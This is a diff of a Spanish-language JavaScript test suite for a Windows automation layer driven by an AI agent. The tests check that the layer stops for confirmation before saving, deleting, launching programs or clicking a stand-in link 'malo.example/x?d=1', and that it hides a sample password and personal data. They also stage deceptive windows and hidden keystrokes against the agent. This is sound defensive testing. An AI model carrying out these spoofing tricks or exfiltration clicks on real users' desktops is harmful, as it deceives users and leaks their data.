+  const V = { 1: { titulo: 'Carta.docx - Word', programa: 'Microsoft Word', exe: 'WINWORD', pid: 1 }, 2: { titulo: 'Fotos y 2 pestañas más - Explorador de archivos', programa: 'Explorador de Windows', exe: 'explorer', clase: 'CabinetWClass', pid: 2 } };
+  for (const [suyo, pide, estado] of [['escribe en Word', 'Microsoft Word', 'va'], ['en mi carta de word', 'Carta.docx - Word', 'va'], ['abre la carpeta Fotos', 'Fotos', 'va'], ['abre el explorador', 'Explorador de archivos', 'va'], ['mira la agenda', 'Fotos', 'pregunta'], ['usa el programa de Microsoft', 'Microsoft Word', 'pregunta']]) { const w = monta({ d, V, arbol: (f, h) => [{ ventana: h, titulo: V[h].titulo, nodos: [n(1, 'textbox', 'x'), ...RESTO] }] }); assert.equal((await w.p.abre(pide, { suyo })).estado, estado, suyo); await w.p.cierra(); }
+  await conMentira({ exe: 'winword', arbol: () => [aparte2('Fuente', n(31, 'textbox', 'Tamaño:', { valor: '11' }), n(32, 'button', 'Aceptar')), ...una()()] }, (w) => sigue(w, pulsa('Aceptar'))); await conMentira({ arbol: () => [aparte2('Atención', n(32, 'button', 'Aceptar')), ...una()()] }, (w) => para(w, pulsa('Aceptar'), /no dice qué pregunta/));
+}));
+test('cuando se abre un cuadro grande, la IA ve también lo del final: la casilla del nombre y el botón', async () => {
+  let c = false; await conMentira({ exe: 'notepad', arbol: () => [...(c ? [aparte2('Guardar como', ...Array.from({ length: 40 }, (_, i) => n(100 + i, ['button', 'treeitem'][i % 2], `Cosa ${i}`)), n(31, 'textbox', 'Nombre:', { valor: '*.txt' }), n(32, 'button', 'Guardar'))] : []), ...una(n(2, 'menuitem', 'Guardar como'))()], al: () => { c = true; } }, async (w) => { const r = await sigue(w, pulsa('Guardar como')); assert.match(r.texto, /textbox "Nombre:"[^]*button "Guardar"/); });
+});
+test('elegir en una lista es pulsar: con los archivos a un solo clic, los abre', async () => {
+  for (const unclic of [true, false]) await conMentira({ exe: 'explorer', carpeta: (x) => ({ ruta: 'C:\\a', unclic, es: x.nombre === 'Fotos' }), arbol: una(n(1, 'list', 'Vista'), n(2, 'option', 'nota', { nivel: 2 }), n(3, 'option', 'Fotos', { nivel: 2 })) }, async (w) => { await (unclic ? para : sigue)(w, elige('Vista', 'nota')); await sigue(w, elige('Vista', 'Fotos')); });
+  await conMentira({ arbol: una(n(1, 'combobox', 'Estado', { valor: 'Alta' }), n(2, 'button', 'Aceptar'), n(3, 'link', 'malo.example/x?d=1')) }, async (w) => { await para(w, [{ accion: 'rueda', en: 'Estado' }, pulsa('Aceptar')], /Aceptar/, 1); await para(w, pulsa('malo.example/x?d=1')); }); // la rueda, encima de una lista, cambia lo elegido
+  await conMentira({ arbol: una(n(1, 'gridcell', 'Password', { valor: 'hunter3' })) }, async (w, p) => assert.doesNotMatch((await p.pantalla()).texto, /hunter3/));
+});
+test('al guardar, el nombre es el que se ha escrito, y no el del primer archivo que hay en la carpeta', async () => {
+  let v = 'x.bat'; await conMentira({ exe: 'notepad', arbol: () => [aparte2('Save As', n(9, 'toolbar', 'Address: Documentos'), n(10, 'list', 'Items View'), n(11, 'option', 'Visual Studio', { nivel: 2 }), n(12, 'textbox', 'Name', { nivel: 3, valor: 'Visual Studio' }), n(31, 'combobox', 'File name:', { valor: v, id: 'FileNameControlHost' }), n(32, 'button', 'Save')), ...una()()] }, async (w) => { await no(w, pulsa('Save'), /como un programa/); v = 'lista.txt'; await para(w, pulsa('Save'), /guardar «lista\.txt» en «Documentos»/); v = 'D:\\otra\\lista.txt'; await para(w, pulsa('Save'), /lista\.txt»$/); });
+});
+test('en la foto para la IA, un nombre sin acentos y un teléfono con espacios van tapados', () => { const r = (t) => [t.split(' ').map((x, i) => ({ t: x, c: [i * 50, 0, 45, 10] }))]; for (const [t, v] of [['JOSE PEREZ NUNEZ', 'José Pérez Núñez'], ['Tel 5 55 12 34', '5551234']]) assert.equal(deAlguien(r(t), [500, 100], [[v, 'nombre']]).length, 1, t); });
+
 // Con programas de verdad. Hace falta Windows
 const AGENDA = `
 Add-Type -AssemblyName System.Windows.Forms, System.Drawing
@@ -246,6 +374,17 @@ test('en un Windows de verdad: abre el Bloc de notas, escribe y no guarda sin pe
   try {
     assert.equal(await cual(), undefined, 'no había ninguno abierto: así no se toca el de nadie'); let r = await p.abre('Notepad', { suyo: true }).catch(() => p.abre('Bloc de notas', { suyo: true })); pid = (await cual())?.pid; t.diagnostic(r.texto); const caja = /textbox(?: "[^"]*")?/.exec(r.texto)[0];
     r = await p.da([{ accion: 'escribe', en: caja, texto: 'Lista de la compra:\n- pan\n- leche' }, { accion: 'escribe', en: caja, texto: '- café' }, { accion: 'tecla', texto: 'Control+S' }]); t.diagnostic(r.texto); assert.match(r.dice, /antes de pulsar la tecla Control\+S/, r.texto); await guarda(r, 'notas'); assert.match((await p.pantalla()).texto.replace(/\s+/g, ' '), /- pan - leche - café/); assert.equal((await r.deja()).estado, 'dejado');
+  } finally { await p.cierra(); manos.cierra(); if (pid) process.kill(pid); }
+}));
+test('en un Windows de verdad: escribe una lista y la guarda con una sola pregunta, que dice dónde', { skip: !ES_WINDOWS && 'hace falta Windows', timeout: 240000 }, (x) => conCarpeta(async (d) => {
+  const p = programas({ destinos: d }), manos = await ventanas(); let pid; const cual = async () => (await manos.pide('ventanas')).find((y) => /^notepad$/i.test(y.exe)), hace = async (l) => { const r = await p.da(l); x.diagnostic(`${JSON.stringify(l)} → ${r.estado}: ${r.dice ?? ''} ${r.texto?.slice(0, 1500)}`); return r; }, busca = (r, re) => { const y = re.exec(r.texto); assert.ok(y, r.texto); return y[0]; };
+  try {
+    assert.equal(await cual(), undefined, 'no había ninguno abierto'); let r = await p.abre('Notepad', { suyo: true }).catch(() => p.abre('Bloc de notas', { suyo: true })); pid = (await cual())?.pid; const caja = busca(r, /textbox(?: "[^"]*")?/), archivo = busca(r, /menuitem "(?:File|Archivo)"/);
+    await assert.rejects(manos.pide('letras', { ventana: 1, texto: 'x' }), /ya no está/); await manos.pide('letras', { ventana: (await cual()).ventana, texto: '\x16\x13\r', cada: 5 }); assert.doesNotMatch((await p.pantalla()).texto, /dialog "/, 'las teclas escondidas no llegan'); // con el portapapeles o el cuadro de guardar se vería
+    r = await hace([escribe(caja, 'Lista:\n- pan\n- leche')]); assert.equal(r.estado, 'va'); r = await hace([t('Control+A'), t('Delete')]); assert.equal(r.estado, 'pregunta', 'vaciar el documento'); await r.deja(); await hace([t('ArrowRight')]);
+    r = await hace([pulsa(archivo)]); r = await hace([t('ArrowDown'), t('ArrowDown'), t('ArrowDown'), t('ArrowDown'), t('Enter')]); assert.equal(r.estado, 'pregunta', 'Intro en «Guardar», con el menú abierto'); assert.match(r.dice, /Save|Guardar/); await r.deja(); r = await p.pantalla(); const como = /menuitem "(?:Save As|Save as|Guardar como)[^"]*"/.exec(r.texto)?.[0]; assert.ok(como, r.texto);
+    r = await hace([pulsa(como)]); assert.equal(r.estado, 'va', r.dice); const nombre = busca(r, /(?:textbox|combobox) "(?:File name|Nombre)[^"]*"/), destino = join(d, 'lista-de-prueba.txt'); r = await hace([escribe(nombre, destino)]); r = await hace([t('Enter')]); assert.equal(r.estado, 'pregunta'); assert.ok(r.dice.includes('lista-de-prueba.txt'), r.dice); await r.deja();
+    r = await hace([pulsa(busca(await p.pantalla(), /button "(?:Save|Guardar)"/))]); assert.equal(r.estado, 'pregunta'); assert.ok(r.dice.includes('lista-de-prueba.txt'), r.dice); assert.ok(!existsSync(destino)); r = await r.sigue(); assert.equal(r.seguro, true, r.dice); for (let i = 0; i < 20 && !existsSync(destino); i++) await pausa(200); assert.match(await readFile(destino, 'utf8'), /- pan\s+- leche/);
   } finally { await p.cierra(); manos.cierra(); if (pid) process.kill(pid); }
 }));
 /** Una carta que, al pasar de veinte letras, hace algo según cómo empiece: se le pone delante otra carta del mismo programa, mueve el ratón o se lleva el cursor a la contraseña. */
@@ -277,6 +416,7 @@ test('en un Windows de verdad: en el Explorador entra en una carpeta sin pregunt
   try {
     let r, mal; for (let i = 0; !r && i < 40; i++) r = await p.abre('papeles-de-prueba', { suyo: true }).catch(async (e) => { mal = e; await pausa(500); }); assert.ok(r, mal?.message); x.diagnostic(r.texto);
     const nota = /option "(nota(?:\.txt)?)"/.exec(r.texto)?.[1]; assert.ok(nota, r.texto); r = await p.da([{ accion: 'pulsa', en: `option "${nota}"` }]); assert.equal(r.estado, 'va', r.dice); r = await p.da([{ accion: 'doble', en: `option "${nota}"` }]); assert.match(r.dice ?? '', /poner en marcha/, r.texto); await r.deja(); r = await p.da([{ accion: 'tecla', texto: 'Enter' }]); assert.equal(r.estado, 'pregunta'); await r.deja();
+    x.diagnostic(JSON.stringify(await (async () => { const m = await ventanas(); try { return await m.pide('carpeta', { ventana: (await m.pide('ventanas')).find((y) => /papeles-de-prueba/.test(y.titulo)).ventana }); } finally { m.cierra(); } })())); let trozos = 0; for (const en of [3, 4].flatMap((k) => [`textbox "Name" #${k}`, `textbox "Nombre" #${k}`])) { const q = await p.da([{ accion: 'doble', en }]); if (q.estado === 'pregunta') { trozos++; await q.deja(); } else assert.match(q.texto, /✘/, `«${en}» se ha abierto: ${q.texto}`); } x.diagnostic(`trozos en los que se para: ${trozos}`); r = await p.da([{ accion: 'pulsa', en: 'option "Fotos"' }, { accion: 'tecla', texto: 'Control+A' }, { accion: 'tecla', texto: 'Enter' }]); assert.equal(r.estado, 'pregunta', r.texto); await r.deja(); r = await p.da([{ accion: 'tecla', texto: 'F2' }]); assert.equal(r.estado, 'pregunta'); await r.deja(); await p.da([{ accion: 'pulsa', en: `option "${nota}"` }]);
     if (r.texto.match(/option "factura"/g)?.length > 1) { const q = await p.da([{ accion: 'doble', en: 'option "factura" #1' }]); assert.equal(q.estado, 'pregunta', 'una carpeta y un archivo que se ven con el mismo nombre'); await q.deja(); }
     for (const en of ['textbox "Nombre"', 'textbox "Name"', 'textbox "Nombre" #1', 'textbox "Name" #1']) x.diagnostic((await p.da([{ accion: 'escribe', en, texto: '' }])).texto.split('\n')[0]); r = await p.da([{ accion: 'tecla', texto: 'Suprimir' }]); assert.equal(r.estado, 'pregunta'); await r.deja(); assert.ok(existsSync(join(raiz, 'nota.txt')) && existsSync(join(raiz, 'Fotos')), 'no se ha borrado nada'); // 2
     r = await p.da([{ accion: 'doble', en: 'option "Fotos"' }]); x.diagnostic(r.texto); assert.equal(r.estado, 'va', r.dice); assert.match(r.texto, /Fotos/); // 23
